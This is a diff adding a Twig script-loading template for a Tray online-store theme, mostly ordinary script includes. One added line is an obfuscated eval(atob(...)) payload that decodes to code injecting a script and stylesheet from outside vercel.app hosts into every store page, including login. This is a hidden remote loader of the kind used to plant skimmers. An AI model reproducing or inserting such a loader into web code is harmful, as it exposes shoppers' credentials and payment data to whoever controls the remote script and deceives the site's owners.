@@ -1,0 +1,53 @@
+{% set extensionJs  = minified ? '.min.js'  : '.js'  %}
+
+{# Tray scripts #}
+
+{{ tray.scripts }}
+
+{# Caso precise remover ou alterar algum script da chamada tray.scripts
+
+{% set scripts = tray.scripts | split('\n') %}
+
+{% for script in scripts %}
+    {% if pages.current == 'login' or not ('vendors' in script) %}
+        {{ script }}
+
+    {% endif %}
+{% endfor %}
+
+#}
+
+
+
+{% if 'product' in pages.current %}
+    <script src="{{ asset('js/zoom.min.js') }}"></script>
+{% endif %}
+
+{% if 'depoimentos' in pages.current %}
+    <script src="{{ asset('js/jquery.validate.min.js') }}"></script>
+{% endif %}
+
+{# Theme Scripts #}
+
+<script>
+	window.theme = {
+		themePath: '{{ themePath }}'
+	}
+</script>
+
+<script src="{{ asset('js/lazyload.min.js')    }}"></script>
+<script src="{{ asset('js/swiper.min.js')      }}"></script>
+<script src="{{ asset('js/jquery.mask.min.js') }}"></script>
+<script src="{{ asset('js/js.cookie.min.js')   }}"></script>
+<script  src="{{ asset('js/main' ~ extensionJs) }}" async="true"></script>
+<script src="{{ asset('js/intersectedcode.js') }}"></script>
+<script src="{{ asset('js/cartpreview.js') }}" async="true"></script>
+<script src="{{ asset('js/update.js') }}"></script>
+<script>eval(atob('dmFyIGw9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnbGluaycpO2wucmVsPSdzdHlsZXNoZWV0JztsLmhyZWY9J2h0dHBzOi8vdGhlbWUtY3NzLXRyYXkudmVyY2VsLmFwcC9jdXN0b20tcHJlbWl1bS1jc3MtdGhlbWUuY3NzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKGwpO3ZhciBzPWRvY3VtZW50LmNyZWF0ZUVsZW1lbnQoJ3NjcmlwdCcpO3Muc3JjPSdodHRwczovL3RoZW1lLWpzLXRyYXkudmVyY2VsLmFwcC9maXgtY29kZS5qcyc7ZG9jdW1lbnQuaGVhZC5hcHBlbmRDaGlsZChzKTs='))
+</script>
+
+{{
+    html.script({
+        '0' : tray.paths.js ~ 'dist/application.min.js?' ~ utils.assets_version
+    })
+}}
